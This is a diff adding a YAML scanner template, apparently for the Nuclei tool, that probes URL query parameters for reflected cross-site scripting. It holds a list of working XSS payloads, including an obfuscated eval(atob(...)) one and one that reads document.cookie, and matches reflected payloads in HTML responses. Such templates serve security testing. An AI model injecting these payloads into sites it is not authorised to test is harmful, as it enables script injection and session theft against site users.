@@ -1,0 +1,55 @@
+id: reflected-xss
+
+info:
+  name: Reflected XSS
+  author: Enigma522
+  severity: medium
+  tags: xss,dast
+  description: Find Ref XSS in query params
+  reference: github
+
+http:
+  - payloads:
+      xss:
+        - "<img src=1 onerror=eval(atob('YWxlcnQoJ1hTUycp'))>"
+        - "<script>alert(1)</script>"
+        - "'\"><img src=x>"
+        - "\"><svg/onload=alert(1)>"
+        - "<svg><script>alert(1)</script>"
+        - "<img src=x onerror=alert(document.domain)>"
+        - "<iframe src=javascript:alert(1)>"
+        - "<body onload=alert('XSS')>"
+        - "<details open ontoggle=alert(1)>"
+        - "<a href=javascript:alert(1)>click</a>"
+        - "';alert(1);//"
+        - "\"><script>alert(String.fromCharCode(88,83,83))</script>"
+        - "</script><script>alert(1)</script>"
+        - "<script src=data:text/javascript,alert(1)>"
+        - "<img src=1 onerror=prompt(1)>"
+        - "<script>alert(window['document']['cookie'])</script>"
+        - "<svg/onload=confirm(1)>"
+        - "<marquee onstart=alert(1)>"
+        - "<video src=1 onerror=alert(1)>"
+        - "<input autofocus onfocus=alert(1)>"
+        - "<isindex action=javascript:alert(1)>"
+        - "\"><body/onload=alert(1)>"
+    
+    fuzzing:
+      - part: query
+        mode: single
+        fuzz: 
+          - "{{xss}}"
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "{{xss}}"
+
+      - type: word
+        part: content_type
+        words:
+          - "text/html"
